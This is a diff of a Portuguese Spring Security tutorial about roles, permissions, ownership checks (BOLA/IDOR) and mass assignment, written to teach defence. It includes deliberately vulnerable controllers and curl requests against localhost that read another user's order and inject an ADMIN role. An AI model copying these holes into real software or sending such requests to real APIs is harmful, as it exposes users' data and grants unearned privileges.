-### Regras por rota e método HTTP
-
-```java
-http.authorizeHttpRequests(a -> a
-    .requestMatchers("/api/auth/**").permitAll()
-    .requestMatchers(HttpMethod.GET,    "/api/produtos/**").hasAnyRole("USER", "ADMIN")
-    .requestMatchers(HttpMethod.POST,   "/api/produtos/**").hasRole("ADMIN")
-    .requestMatchers(HttpMethod.DELETE, "/api/produtos/**").hasRole("ADMIN")
-    .requestMatchers("/api/admin/**").hasRole("ADMIN")
-    .anyRequest().denyAll());                 // o que não foi previsto é negado
-```
-
-### Limites do RBAC
-
-RBAC responde "**que tipo** de usuário pode **que tipo** de operação". Ele **não** responde:
-
-- "Esta pessoa pode ver **este** pedido?" (propriedade do dado).
-- "Só em **horário comercial**" ou "só de dentro da rede da empresa" (contexto).
-
-Para isso existem o **controle por posse** e o **ABAC** (*Attribute-Based Access Control*), no próximo tópico.
-
-### Mais exemplos na prática
-
-#### Migration do modelo de papéis e permissões
-
-```sql
--- V20__rbac.sql
-create table papel (
-  id   bigint generated always as identity primary key,
-  nome varchar(40) not null,
-  descricao varchar(160),
-  constraint uk_papel_nome unique (nome)
-);
-
-create table permissao (
-  id   bigint generated always as identity primary key,
-  nome varchar(60) not null,                       -- recurso:acao
-  constraint uk_permissao_nome unique (nome)
-);
-
-create table papel_permissao (
-  papel_id     bigint not null references papel(id) on delete cascade,
+  papel_id     bigint not null references papel(id)     on delete cascade,
   permissao_id bigint not null references permissao(id) on delete cascade,
   primary key (papel_id, permissao_id)
 );
-
-create table usuario_papel (
-  usuario_id bigint not null references usuario(id) on delete cascade,
-  papel_id   bigint not null references papel(id),
-  primary key (usuario_id, papel_id)
-);
-
-insert into papel (nome, descricao) values
-  ('ADMIN','Acesso total'), ('GERENTE','Gestão de pedidos'), ('USER','Cliente');
 
 insert into permissao (nome) values
   ('pedido:ler'), ('pedido:criar'), ('pedido:cancelar'),
@@ -2502,16 +2295,13 @@ insert into papel_permissao (papel_id, permissao_id)
 select p.id, pe.id from papel p, permissao pe where p.nome = 'ADMIN';
 
 insert into papel_permissao (papel_id, permissao_id)
-select p.id, pe.id from papel p join permissao pe on pe.nome in
+select p.id, pe.id from papel p
+join permissao pe on pe.nome in
   ('pedido:ler','pedido:criar','pedido:cancelar','produto:ler','relatorio:ver')
 where p.nome = 'GERENTE';
-
-insert into papel_permissao (papel_id, permissao_id)
-select p.id, pe.id from papel p join permissao pe on pe.nome in ('pedido:ler','pedido:criar','produto:ler')
-where p.nome = 'USER';
 ```
 
-#### Matriz de permissões (documente a sua)
+### A matriz: documente antes de codar
 
 | Operação | USER | GERENTE | ADMIN |
 | --- | --- | --- | --- |
@@ -2523,11 +2313,11 @@ where p.nome = 'USER';
 | Ver relatórios | ✗ | ✓ | ✓ |
 | Gerenciar usuários | ✗ | ✗ | ✓ |
 
-Essa tabela é o que você traduz em código — e o que o revisor confere.
+Essa tabela é o que você traduz em código e o que o revisor confere. Sem ela, cada rota vira uma decisão improvisada.
 
-#### Papéis no token e no `authorizeHttpRequests`
+### Papéis e permissões no token
 
-```java
+```java title="src/main/java/br/com/loja/config/JwtConversorConfig.java"
 @Bean
 JwtAuthenticationConverter conversor() {
     var authorities = new JwtGrantedAuthoritiesConverter();
@@ -2536,32 +2326,37 @@ JwtAuthenticationConverter conversor() {
 
     var conversor = new JwtAuthenticationConverter();
     conversor.setJwtGrantedAuthoritiesConverter(jwt -> {
-        var lista = new ArrayList<GrantedAuthority>(authorities.convert(jwt));
+        var lista = new ArrayList<GrantedAuthority>(
+            Objects.requireNonNull(authorities.convert(jwt)));
+
         List<String> perms = jwt.getClaimAsStringList("perms");
         if (perms != null) perms.forEach(p -> lista.add(new SimpleGrantedAuthority(p)));
-        return lista;                                   // ROLE_* e permissões finas juntas
+        return lista;
     });
     return conversor;
 }
 ```
 
-```java
+:::dica Token não é lugar para 200 permissões
+Cada requisição carrega o token inteiro. Um meio-termo comum: papéis no token, permissões resolvidas no servidor com cache (Fase 5, aula 20).
+:::
+
+### Regras por rota
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
 http.authorizeHttpRequests(a -> a
     .requestMatchers("/api/auth/**").permitAll()
     .requestMatchers(HttpMethod.GET,    "/api/produtos/**").hasAuthority("produto:ler")
     .requestMatchers(HttpMethod.POST,   "/api/produtos/**").hasAuthority("produto:escrever")
-    .requestMatchers(HttpMethod.PUT,    "/api/produtos/**").hasAuthority("produto:escrever")
     .requestMatchers(HttpMethod.DELETE, "/api/produtos/**").hasRole("ADMIN")
     .requestMatchers("/api/relatorios/**").hasAnyRole("GERENTE", "ADMIN")
     .requestMatchers("/api/admin/**").hasRole("ADMIN")
     .anyRequest().authenticated());
 ```
 
-> O token tem tamanho: colocar **200 permissões** em cada requisição é caro. Um meio-termo comum é levar só os papéis no token e resolver as permissões no servidor, com cache (Fase 5, tópico 15).
+### Hierarquia
 
-#### Hierarquia de papéis
-
-```java
+```java title="src/main/java/br/com/loja/config/HierarquiaConfig.java"
 @Bean
 static RoleHierarchy roleHierarchy() {
     return RoleHierarchyImpl.fromHierarchy("""
@@ -2573,48 +2368,26 @@ static RoleHierarchy roleHierarchy() {
 @Bean
 static MethodSecurityExpressionHandler methodSecurityExpressionHandler(RoleHierarchy hierarquia) {
     var handler = new DefaultMethodSecurityExpressionHandler();
-    handler.setRoleHierarchy(hierarquia);              // faz @PreAuthorize respeitar a hierarquia
+    handler.setRoleHierarchy(hierarquia);          // faz @PreAuthorize respeitar a hierarquia
     return handler;
 }
 ```
 
-```java
-@Test void adminHerdaPermissoesDeUser() throws Exception {
-    mvc.perform(get("/api/pedidos").with(jwt().authorities(new SimpleGrantedAuthority("ROLE_ADMIN"))))
-       .andExpect(status().isOk());      // mesmo que a rota exija ROLE_USER
-}
-```
+:::nota Confira a API da sua versão
+`RoleHierarchyImpl.fromHierarchy` e a forma de ligar a hierarquia a `authorizeHttpRequests` mudaram entre versões do Spring Security.
+:::
 
-#### Administração de papéis (só para admin, e auditada)
+### Administrando papéis, com cuidado
 
-```java
-@RestController
-@RequestMapping("/api/admin/usuarios")
-@PreAuthorize("hasRole('ADMIN')")                      // vale para todos os métodos da classe
-class AdminUsuarioController {
-
-    @GetMapping
-    Page<UsuarioResumo> listar(@PageableDefault Pageable p) { return service.listar(p); }
-
-    @PatchMapping("/{id}/papeis")
-    UsuarioResumo definirPapeis(@PathVariable Long id, @Valid @RequestBody PapeisRequest req,
-                                @AuthenticationPrincipal UsuarioAutenticado quemFez) {
-        return service.definirPapeis(id, req.papeis(), quemFez.getId());
-    }
-
-    @PatchMapping("/{id}/ativo")
-    UsuarioResumo ativar(@PathVariable Long id, @RequestBody AtivoRequest req) {
-        return service.definirAtivo(id, req.ativo());
-    }
-}
-```
-
-```java
+```java title="src/main/java/br/com/loja/admin/AdminUsuarioService.java"
 @Transactional
+@PreAuthorize("hasRole('ADMIN')")
 public UsuarioResumo definirPapeis(Long alvoId, Set<String> nomes, Long autorId) {
+
     if (alvoId.equals(autorId) && !nomes.contains("ADMIN")) {
         throw new RegraDeNegocio("Você não pode remover o próprio papel de administrador");
     }
+
     Usuario alvo = repo.findById(alvoId).orElseThrow();
     Set<Papel> novos = papeis.findByNomeIn(nomes);
     if (novos.size() != nomes.size()) throw new RegraDeNegocio("Papel inexistente");
@@ -2623,250 +2396,113 @@ public UsuarioResumo definirPapeis(Long alvoId, Set<String> nomes, Long autorId)
         Map.of("alvo", alvoId, "de", alvo.nomesDosPapeis(), "para", nomes));
 
     alvo.definirPapeis(novos);
-    alvo.incrementarTokenVersion();          // o token antigo ainda carrega os papéis antigos!
+    alvo.incrementarTokenVersion();          // ① o token antigo ainda carrega os papéis antigos
     return UsuarioResumo.de(alvo);
 }
 ```
 
-#### RBAC × ABAC
+```anotacao
+4-6: impedir que o último administrador se rebaixe evita um sistema sem ninguém que possa administrá-lo.
+13-14: toda mudança de permissão é auditada, com autor, alvo e valores antes e depois.
+17: sem isso, o usuário rebaixado continua com os papéis antigos até o token expirar.
+```
 
-```java
-// RBAC: depende do papel
+### Quando RBAC fica pequeno
+
+RBAC responde "que **tipo** de usuário pode que **tipo** de operação". Ele não responde:
+
+- "Esta pessoa pode ver **este** pedido?" → posse do dado (próxima aula)
+- "Só em horário comercial" ou "só da rede da empresa" → contexto, território do ABAC
+
+```java title="src/main/java/br/com/loja/pedido/AprovacaoService.java"
+// RBAC puro
 @PreAuthorize("hasRole('GERENTE')")
-void aprovar(Long pedidoId) { }
+public void aprovar(Long pedidoId) { }
 
-// ABAC: depende de atributos (valor, horário, departamento, dono)
+// ABAC: a decisão depende de atributos
 @PreAuthorize("""
     hasRole('GERENTE')
     and #valor <= @limites.deAprovacaoPara(authentication.name)
     and @calendario.emHorarioComercial()
     """)
-void aprovarComLimite(Long pedidoId, BigDecimal valor) { }
+public void aprovarComLimite(Long pedidoId, BigDecimal valor) { }
 ```
 
-```java
-@Component("limites")
-class LimitesDeAprovacao {
-    BigDecimal deAprovacaoPara(String login) { /* consulta cacheada */ return new BigDecimal("10000"); }
-}
+:::mapa Mapa mental
+Papel agrupa permissões; usuário recebe papéis. Administração vira trocar papel, não revisar telas.
+`hasRole` acrescenta `ROLE_`; `hasAuthority` compara exatamente.
+Documente a matriz de permissões: ela é o contrato que o código implementa.
+Mudou o papel, invalide o token.
+RBAC não resolve posse do dado nem contexto.
+:::
+
+```quiz
+P: Por que `hasRole("ROLE_ADMIN")` nega acesso a todos?
++ Porque o Spring acrescenta o prefixo e passa a procurar `ROLE_ROLE_ADMIN`
+- Porque `hasRole` não aceita sublinhado
+- Porque falta `@EnableMethodSecurity`
+- Porque o papel precisa estar em minúsculas
+> Use `hasRole("ADMIN")` ou `hasAuthority("ROLE_ADMIN")`, nunca os dois juntos.
+
+P: Um administrador rebaixa um usuário para `USER`. Por que incrementar a versão do token?
++ Porque o token já emitido continua carregando o papel antigo até expirar
+- Para registrar a mudança na auditoria
+- Para forçar a atualização do cache de permissões do banco
+- Porque o Spring exige ao alterar authorities
+> Sem isso, existe uma janela em que a pessoa rebaixada ainda age como antes.
+
+P: Qual é o limite do RBAC?
++ Ele não decide sobre **qual** registro específico a pessoa pode acessar
+- Ele não suporta mais de três papéis
+- Ele não funciona com JWT
+- Ele exige hierarquia
+> Posse do dado e contexto exigem autorização em nível de método ou de consulta.
+
+P: Por que documentar a matriz de permissões antes de codar?
++ Porque ela vira o contrato que o código implementa e o revisor confere
+- Porque o Spring gera a configuração a partir dela
+- Porque é exigência da LGPD
+- Para o front-end esconder botões
+> Sem a matriz, cada rota recebe uma decisão improvisada — e algumas ficam sem decisão nenhuma.
 ```
 
 ---
 
-### Erros comuns
+## 12. Autorização de método e posse do dado
 
-- `hasRole("ROLE_ADMIN")`: o Spring já acrescenta o prefixo; o resultado procura `ROLE_ROLE_ADMIN`.
-- Papéis demais ou "super papel" distribuído a todos.
-- Esquecer `anyRequest().denyAll()`/`authenticated()` ao final.
-- Guardar o papel apenas no front-end.
-- Alterar papéis do usuário e **não** invalidar o token antigo (que ainda carrega o papel antigo).
+A falha número um em APIs não é falta de login: é usuário autenticado acessando o dado de outro. Esta aula trata disso.
 
-### Exercícios
+:::definicao BOLA / IDOR
+*Broken Object Level Authorization*: a API verifica **quem** é o usuário, mas não verifica se **aquele objeto** pertence a ele. Trocar o número na URL é o ataque completo.
+:::
 
-1. Modele `usuario`, `papel`, `permissao` e as tabelas de junção com migrations Flyway (Fase 5).
-2. Crie os papéis `ADMIN` e `USER` e faça `/api/admin/**` aceitar só `ADMIN`.
-3. Defina authorities finas (`pedido:ler`, `pedido:cancelar`) e proteja uma rota com `hasAuthority`.
-4. Implemente a hierarquia `ADMIN > USER` e teste.
+### Reproduzindo
 
----
-## 8. Controle de permissões: métodos, dados e posse
-
-A regra por rota diz "quem entra". Mas a falha mais comum em APIs reais é outra: **o usuário certo acessando o dado errado**. Este tópico trata da segurança **no método** e **por dono do recurso**.
-
-### Segurança de métodos
-
-Habilite uma vez:
-
-```java
-@Configuration
-@EnableMethodSecurity            // ativa @PreAuthorize, @PostAuthorize, @PreFilter, @PostFilter
-class MethodSecurityConfig {}
-```
-
-Por baixo, é **AOP** (Fase 4): o Spring cria um **proxy** que avalia a regra **antes** (ou depois) do método. Portanto valem as mesmas armadilhas de proxy: a **auto-invocação** (`this.metodo()`) **ignora** a regra.
-
-```java
-@Service
-class PedidoService {
-
-    @PreAuthorize("hasRole('ADMIN')")
-    void excluir(Long id) { ... }
-
-    @PreAuthorize("hasAuthority('pedido:cancelar')")
-    void cancelar(Long id) { ... }
-
-    @PreAuthorize("hasAnyRole('ADMIN','GERENTE')")
-    List<Pedido> listarTodos() { ... }
-}
-```
-
-| Anotação | Quando avalia | Uso |
-| --- | --- | --- |
-| `@PreAuthorize` | **Antes** de executar | O mais usado |
-| `@PostAuthorize` | **Depois**, com acesso ao retorno (`returnObject`) | Checar o dono do objeto retornado |
-| `@PreFilter` / `@PostFilter` | Filtra coleções de entrada/saída | Casos pontuais (cuidado com desempenho) |
-| `@Secured`, `@RolesAllowed` | Versões simples, sem expressões | Legado |
-
-### Expressões SpEL úteis
-
-| Expressão | Significado |
-| --- | --- |
-| `hasRole('ADMIN')`, `hasAnyRole(...)` | Papéis |
-| `hasAuthority('x')`, `hasAnyAuthority(...)` | Authorities exatas |
-| `isAuthenticated()`, `permitAll()`, `denyAll()` | Estado |
-| `authentication.name` | Login do usuário atual |
-| `principal` | O objeto principal (`UserDetails`, `Jwt`…) |
-| `#parametro` | Valor de um parâmetro do método |
-| `@bean.metodo(...)` | Chama um bean seu para regras complexas |
-| `returnObject` | Valor de retorno (só `@PostAuthorize`) |
-
-### Posse do recurso (o antídoto do BOLA/IDOR)
-
-**Cenário:** `GET /api/pedidos/42`. O usuário está autenticado e tem papel `USER`, mas o pedido 42 é de **outra pessoa**. Só o papel não basta.
-
-**Opção 1: regra no método, comparando dono e usuário:**
-
-```java
-@PostAuthorize("returnObject.clienteEmail == authentication.name or hasRole('ADMIN')")
-Pedido buscar(Long id) {
-    return repo.findById(id).orElseThrow(() -> new PedidoNaoEncontrado(id));
-}
-```
-
-**Opção 2: bean de autorização reutilizável (mais clara e testável):**
-
-```java
-@Component("pedidoAuth")
-class PedidoAuthorization {
-
-    private final PedidoRepository repo;
-    PedidoAuthorization(PedidoRepository repo) { this.repo = repo; }
-
-    boolean ehDono(Long pedidoId, Authentication auth) {
-        return repo.existsByIdAndClienteEmail(pedidoId, auth.getName());
-    }
-}
-```
-
-```java
-@PreAuthorize("hasRole('ADMIN') or @pedidoAuth.ehDono(#id, authentication)")
-Pedido buscar(Long id) { ... }
-
-@PreAuthorize("@pedidoAuth.ehDono(#id, authentication)")
-void cancelar(Long id) { ... }
-```
-
-**Opção 3 (a mais robusta): filtrar pela posse na própria consulta.** Em vez de buscar e depois conferir, **inclua o dono na query**, de modo que o dado de terceiros **nem seja carregado**:
-
-```java
-interface PedidoRepository extends JpaRepository<Pedido, Long> {
-    Optional<Pedido> findByIdAndClienteEmail(Long id, String email);
-    Page<Pedido> findByClienteEmail(String email, Pageable pageable);
-}
-
-Pedido buscarMeu(Long id, Authentication auth) {
-    return repo.findByIdAndClienteEmail(id, auth.getName())
-        .orElseThrow(() -> new PedidoNaoEncontrado(id));     // 404, não revela que existe
-}
-```
-
-Detalhe de design: para dados de terceiros, devolver **404** em vez de **403** evita revelar a existência do recurso.
-
-### Nunca confie no identificador vindo do cliente
-
-```java
-// RUIM: o cliente diz quem ele é
-@GetMapping("/api/pedidos")
-List<Pedido> listar(@RequestParam Long clienteId) { ... }     // troque o id e veja os pedidos de outros
-
-// BOM: a identidade vem do token
-@GetMapping("/api/pedidos")
-List<Pedido> listar(@AuthenticationPrincipal Jwt jwt) {
-    return service.listarDoUsuario(jwt.getSubject());
-}
-```
-
-### Mass assignment: o cliente não escolhe papéis
-
-```java
-// RUIM: o JSON pode trazer "papeis": ["ADMIN"]
-@PostMapping("/api/usuarios")
-Usuario criar(@RequestBody Usuario u) { return repo.save(u); }
-
-// BOM: DTO só com os campos permitidos; papel definido pelo servidor
-record CadastroRequest(@NotBlank @Email String email, @NotBlank @Size(min = 10, max = 64) String senha) {}
-```
-
-DTOs (Fase 4) não são só estilo: são **barreira de segurança**.
-
-### Autorização no nível de campo
-
-Alguns campos só alguns papéis veem (por exemplo, `salario`). Prefira **DTOs diferentes por perfil** a esconder campos com anotações do Jackson:
-
-```java
-record FuncionarioPublico(Long id, String nome, String cargo) {}
-record FuncionarioRh(Long id, String nome, String cargo, BigDecimal salario) {}
-```
-
-### ABAC: decisões por atributos
-
-Quando a regra depende de **atributos** (departamento, valor do pedido, horário, localização), o RBAC fica pequeno. Você pode implementar com SpEL + beans, ou com um `AuthorizationManager` próprio:
-
-```java
-@PreAuthorize("hasRole('GERENTE') and #valor.compareTo(@limites.deAprovacao()) <= 0")
-void aprovar(Long id, BigDecimal valor) { ... }
-```
-
-### Testando autorização
-
-A Fase 7 aprofunda, mas já escreva testes que provam **negativas**:
-
-```java
-@WebMvcTest(PedidoController.class)
-class PedidoControllerSecurityTest {
-
-    @Autowired MockMvc mvc;
-
-    @Test
-    void semTokenDeveRetornar401() throws Exception {
-        mvc.perform(get("/api/pedidos/1")).andExpect(status().isUnauthorized());
-    }
-
-    @Test
-    @WithMockUser(roles = "USER")
-    void userNaoPodeExcluir() throws Exception {
-        mvc.perform(delete("/api/pedidos/1")).andExpect(status().isForbidden());
-    }
-
-    @Test
-    void adminPodeExcluirComJwt() throws Exception {
-        mvc.perform(delete("/api/pedidos/1")
-                .with(jwt().authorities(new SimpleGrantedAuthority("ROLE_ADMIN"))))
-           .andExpect(status().isNoContent());
-    }
-}
-```
-
-### Mais exemplos na prática
-
-#### Reproduzindo o BOLA (e corrigindo)
-
-```java
-// VULNERÁVEL: autentica, mas não verifica de quem é o pedido
+```java title="src/main/java/br/com/loja/pedido/PedidoController.java"
+// ❌ VULNERÁVEL
 @GetMapping("/api/pedidos/{id}")
 PedidoDto buscar(@PathVariable Long id) {
     return PedidoDto.de(repo.findById(id).orElseThrow());
 }
 ```
 
-```bash
-# usuário A, autenticado, lê o pedido do usuário B só trocando o número
-curl -H "Authorization: Bearer $TOKEN_A" localhost:8080/api/pedidos/1   # seu    → 200
-curl -H "Authorization: Bearer $TOKEN_A" localhost:8080/api/pedidos/2   # do B   → 200 (falha!)
+```bash title="terminal"
+curl -H "Authorization: Bearer $TOKEN_ANA" localhost:8080/api/pedidos/1   # dela:    200
+curl -H "Authorization: Bearer $TOKEN_ANA" localhost:8080/api/pedidos/2   # do Bruno: 200 ← falha
 ```
 
-```java
-// CORRETO: o dono entra na CONSULTA
+### Correção 1: o dono entra na consulta
+
+```java title="src/main/java/br/com/loja/pedido/PedidoRepository.java"
+public interface PedidoRepository extends JpaRepository<Pedido, Long> {
+    Optional<Pedido> findByIdAndClienteId(Long id, Long clienteId);
+    Page<Pedido> findByClienteId(Long clienteId, Pageable pageable);
+    boolean existsByIdAndClienteId(Long id, Long clienteId);
+}
+```
+
+```java title="src/main/java/br/com/loja/pedido/PedidoController.java"
+// ✅ o dado de outro NEM É CARREGADO
 @GetMapping("/api/pedidos/{id}")
 PedidoDto buscar(@PathVariable Long id, @AuthenticationPrincipal UsuarioAutenticado u) {
     return repo.findByIdAndClienteId(id, u.getId())
@@ -2875,26 +2511,23 @@ PedidoDto buscar(@PathVariable Long id, @AuthenticationPrincipal UsuarioAutentic
 }
 ```
 
-```java
-interface PedidoRepository extends JpaRepository<Pedido, Long> {
-    Optional<Pedido> findByIdAndClienteId(Long id, Long clienteId);
-    Page<Pedido> findByClienteId(Long clienteId, Pageable pageable);
-    boolean existsByIdAndClienteId(Long id, Long clienteId);
-}
-```
+:::dica Por que 404 e não 403
+Responder 403 confirma que o pedido 2 existe. Em uma API pública, isso já é vazamento de informação: dá para mapear quantos pedidos existem e em que faixa de ids.
+:::
 
-#### Bean de autorização reutilizável
+### Correção 2: bean de autorização
 
-```java
+```java title="src/main/java/br/com/loja/pedido/PedidoAuthorization.java"
 @Component("pedidoAuth")
-class PedidoAuthorization {
+public class PedidoAuthorization {
 
     private final PedidoRepository repo;
-    PedidoAuthorization(PedidoRepository repo) { this.repo = repo; }
+
+    public PedidoAuthorization(PedidoRepository repo) { this.repo = repo; }
 
     public boolean ehDono(Long pedidoId, Authentication auth) {
-        if (!(auth.getPrincipal() instanceof UsuarioAutenticado u)) return false;
-        return repo.existsByIdAndClienteId(pedidoId, u.getId());
+        return auth.getPrincipal() instanceof UsuarioAutenticado u
+            && repo.existsByIdAndClienteId(pedidoId, u.getId());
     }
 
     public boolean podeCancelar(Long pedidoId, Authentication auth) {
@@ -2907,9 +2540,9 @@ class PedidoAuthorization {
 }
 ```
 
-```java
+```java title="src/main/java/br/com/loja/pedido/PedidoService.java"
 @Service
-class PedidoService {
+public class PedidoService {
 
     @PreAuthorize("hasRole('ADMIN') or @pedidoAuth.ehDono(#id, authentication)")
     public PedidoDto detalhar(Long id) { /* … */ }
@@ -2922,112 +2555,87 @@ class PedidoService {
 }
 ```
 
-#### `AuthorizationManager`: regra complexa fora da expressão
+```java title="src/main/java/br/com/loja/config/MethodSecurityConfig.java"
+@Configuration
+@EnableMethodSecurity           // ① sem isto, @PreAuthorize é DECORAÇÃO
+class MethodSecurityConfig {}
+```
 
-```java
-@Component
-class PedidoAuthorizationManager implements AuthorizationManager<RequestAuthorizationContext> {
+:::erro Esquecer `@EnableMethodSecurity`
+As anotações não dão erro: simplesmente não fazem nada. A rota fica aberta e nada no log avisa. É por isso que o teste negativo (abaixo) é obrigatório.
+:::
 
-    private final PedidoRepository repo;
+### Expressões disponíveis
 
-    @Override
-    public AuthorizationDecision check(Supplier<Authentication> auth, RequestAuthorizationContext ctx) {
-        Authentication a = auth.get();
-        if (a == null || !a.isAuthenticated()) return new AuthorizationDecision(false);
-        if (temPapel(a, "ROLE_ADMIN")) return new AuthorizationDecision(true);
+| Expressão | Significado |
+| --- | --- |
+| `hasRole('ADMIN')`, `hasAnyRole(...)` | Papéis |
+| `hasAuthority('x')` | Authority exata |
+| `isAuthenticated()`, `permitAll()`, `denyAll()` | Estado |
+| `authentication.name` | Login do usuário |
+| `principal` | O objeto principal |
+| `#parametro` | Valor de um parâmetro do método |
+| `@bean.metodo(...)` | Chama um bean seu |
+| `returnObject` | Retorno (só em `@PostAuthorize`) |
 
-        Long id = Long.valueOf(ctx.getVariables().get("id"));
-        Long usuarioId = ((UsuarioAutenticado) a.getPrincipal()).getId();
-        return new AuthorizationDecision(repo.existsByIdAndClienteId(id, usuarioId));
-    }
+### Nunca confie no identificador do cliente
+
+```java title="src/main/java/br/com/loja/pedido/PedidoController.java"
+// ❌ o cliente diz quem ele é
+@GetMapping("/api/pedidos")
+List<PedidoDto> listar(@RequestParam Long clienteId) { /* troque o id e veja os pedidos de outro */ }
+
+// ✅ a identidade vem do token
+@GetMapping("/api/pedidos")
+Page<PedidoDto> listar(@AuthenticationPrincipal UsuarioAutenticado u,
+                       @PageableDefault Pageable pageable) {
+    return repo.findByClienteId(u.getId(), pageable).map(PedidoDto::de);
 }
 ```
 
-```java
-http.authorizeHttpRequests(a -> a
-    .requestMatchers("/api/pedidos/{id}/**").access(pedidoAuthorizationManager)
-    .anyRequest().authenticated());
-```
+### Mass assignment
 
-#### Evitando mass assignment
-
-```java
-// VULNERÁVEL: o JSON pode trazer campos que o cliente não deveria controlar
+```java title="src/main/java/br/com/loja/usuario/UsuarioController.java"
+// ❌ aceita qualquer campo da entidade
 @PostMapping("/api/usuarios")
 Usuario criar(@RequestBody Usuario u) { return repo.save(u); }
 ```
 
-```bash
+```bash title="terminal — o ataque"
 curl -X POST localhost:8080/api/usuarios -H 'Content-Type: application/json' \
-  -d '{"email":"x@x.com","senhaHash":"...","papeis":[{"nome":"ADMIN"}],"ativo":true}'
+  -d '{"email":"x@x.com","senhaHash":"…","papeis":[{"nome":"ADMIN"}],"ativo":true}'
 ```
 
-```java
-// CORRETO: DTO fechado, papel definido pelo servidor
+```java title="src/main/java/br/com/loja/usuario/CriarUsuarioRequest.java"
+// ✅ DTO fechado: o papel vem do servidor
 public record CriarUsuarioRequest(@NotBlank @Email String email,
                                   @NotBlank @Size(min = 12, max = 64) String senha,
                                   @NotBlank String nome) {}
 ```
 
-```yaml
+```yaml title="src/main/resources/application.yml"
 spring:
   jackson:
     deserialization:
-      fail-on-unknown-properties: true      # recusa campos inesperados em vez de ignorar
+      fail-on-unknown-properties: true      # recusa campos inesperados
 ```
 
-#### Autorização em nível de campo
+### Autorização em nível de campo
 
-```java
-// em vez de esconder campo com anotação, devolva DTOs diferentes
+```java title="src/main/java/br/com/loja/rh/FuncionarioController.java"
 @GetMapping("/api/funcionarios/{id}")
 Object detalhar(@PathVariable Long id, Authentication auth) {
     Funcionario f = service.porId(id);
     boolean rh = auth.getAuthorities().stream()
-        .anyMatch(a -> a.getAuthority().equals("ROLE_RH") || a.getAuthority().equals("ROLE_ADMIN"));
-    return rh ? FuncionarioRh.de(f) : FuncionarioPublico.de(f);
+        .map(GrantedAuthority::getAuthority)
+        .anyMatch(a -> a.equals("ROLE_RH") || a.equals("ROLE_ADMIN"));
+    return rh ? FuncionarioRh.de(f) : FuncionarioPublico.de(f);      // DTOs diferentes
 }
 ```
 
-```java
-// filtrando coleção (cuidado com o custo em listas grandes)
-@PostFilter("filterObject.clienteId == principal.id or hasRole('ADMIN')")
-List<PedidoDto> listarTudo() { /* … */ }
-```
+### Os testes que provam as negativas
 
-Para listas, **filtrar na consulta** é sempre melhor do que filtrar depois:
-
-```java
-Page<PedidoDto> meus(@AuthenticationPrincipal UsuarioAutenticado u, Pageable p) {
-    return repo.findByClienteId(u.getId(), p).map(PedidoDto::de);
-}
-```
-
-#### Multi-tenant: o filtro que não pode faltar
-
-```java
-@Entity
-@FilterDef(name = "tenantFilter", parameters = @ParamDef(name = "tenantId", type = Long.class))
-@Filter(name = "tenantFilter", condition = "tenant_id = :tenantId")
-class Pedido { @Column(name = "tenant_id", nullable = false, updatable = false) Long tenantId; }
-```
-
-```java
-@Component
-class TenantAspect {
-    @PersistenceContext private EntityManager em;
-
-    @Before("@annotation(org.springframework.transaction.annotation.Transactional)")
-    void ativarFiltro() {
-        Long tenant = TenantContext.atual();
-        em.unwrap(Session.class).enableFilter("tenantFilter").setParameter("tenantId", tenant);
-    }
-}
-```
-
-#### Testes que provam as negativas
-
-```java
+```java title="src/test/java/br/com/loja/seguranca/AutorizacaoIT.java"
 @SpringBootTest
 @AutoConfigureMockMvc
 class AutorizacaoIT {
@@ -3045,286 +2653,111 @@ class AutorizacaoIT {
 
     @Test void naoDonoRecebe404() throws Exception {
         mvc.perform(get("/api/pedidos/1").with(jwt().jwt(j -> j.subject("2"))))
-           .andExpect(status().isNotFound());             // não revela que o pedido existe
+           .andExpect(status().isNotFound());              // não revela a existência
     }
 
     @Test void userNaoCadastraProduto() throws Exception {
-        mvc.perform(post("/api/produtos").with(jwt().authorities(new SimpleGrantedAuthority("ROLE_USER")))
+        mvc.perform(post("/api/produtos")
+                .with(jwt().authorities(new SimpleGrantedAuthority("ROLE_USER")))
                 .contentType(MediaType.APPLICATION_JSON).content("{}"))
            .andExpect(status().isForbidden());
     }
 
-    @Test void papelNoCorpoEIgnorado() throws Exception {
+    @Test void papelNoCorpoEhIgnorado() throws Exception {
         mvc.perform(post("/api/auth/cadastro").contentType(MediaType.APPLICATION_JSON)
                 .content("""
                     {"email":"x@x.com","senha":"senha-de-teste-123","nome":"X","papeis":["ADMIN"]}"""))
-           .andExpect(status().isBadRequest());           // campo desconhecido recusado
+           .andExpect(status().isBadRequest());
     }
 }
 ```
 
+:::mapa Mapa mental
+Papel diz **o que** você pode fazer; posse diz **sobre qual registro**.
+A defesa mais forte é a consulta: `findByIdAndClienteId` nem carrega o dado alheio.
+404 em vez de 403 para dado de terceiros.
+Identidade sempre do token, nunca de parâmetro.
+DTO fechado contra mass assignment, e `@EnableMethodSecurity` sem falta.
+Cada regra precisa de um teste que prova a negativa.
+:::
+
+```quiz
+P: Qual é a correção mais robusta para BOLA?
++ Incluir o dono na consulta, para o registro de terceiros nem ser carregado
+- Verificar o dono depois de carregar, com um `if`
+- Usar UUID em vez de id sequencial
+- Esconder o botão no front-end
+> UUID dificulta adivinhar, mas não é autorização: quem souber o id ainda acessa.
+
+P: Por que responder 404 em vez de 403 quando o recurso é de outro usuário?
++ Porque 403 confirma que o recurso existe, o que já é informação útil ao atacante
+- Porque 403 é reservado para administradores
+- Porque o Spring não permite 403 em `@PreAuthorize`
+- Porque 404 é mais rápido
+> A regra é não revelar nada sobre recursos aos quais a pessoa não tem acesso.
+
+P: O que acontece se você usar `@PreAuthorize` sem `@EnableMethodSecurity`?
++ A anotação é ignorada silenciosamente, e o método fica desprotegido
+- A aplicação não sobe
+- O Spring registra um aviso no log
+- A anotação funciona apenas em controllers
+> É um dos erros mais perigosos justamente por não gerar sinal nenhum.
+
+P: Por que `fail-on-unknown-properties: true` ajuda contra mass assignment?
++ Porque um campo inesperado no JSON passa a gerar erro, em vez de ser ignorado em silêncio
+- Porque valida os tipos dos campos
+- Porque impede requisições grandes
+- Porque criptografa o corpo
+> A defesa principal continua sendo o DTO fechado; isso é a rede de segurança.
+```
+
 ---
 
-### Erros comuns
+## 13. CORS: o que é, o que não é
 
-- Proteger só a rota e **esquecer a posse do dado** (BOLA).
-- Confiar em `clienteId` vindo de parâmetro ou corpo.
-- `@PreAuthorize` em método chamado por `this.` (proxy ignorado).
-- Esquecer `@EnableMethodSecurity` (as anotações viram **decorativas**, sem erro algum).
-- Expor entidades JPA na API (campos internos, `papeis`, `senhaHash`).
-- Só testar o "caminho feliz".
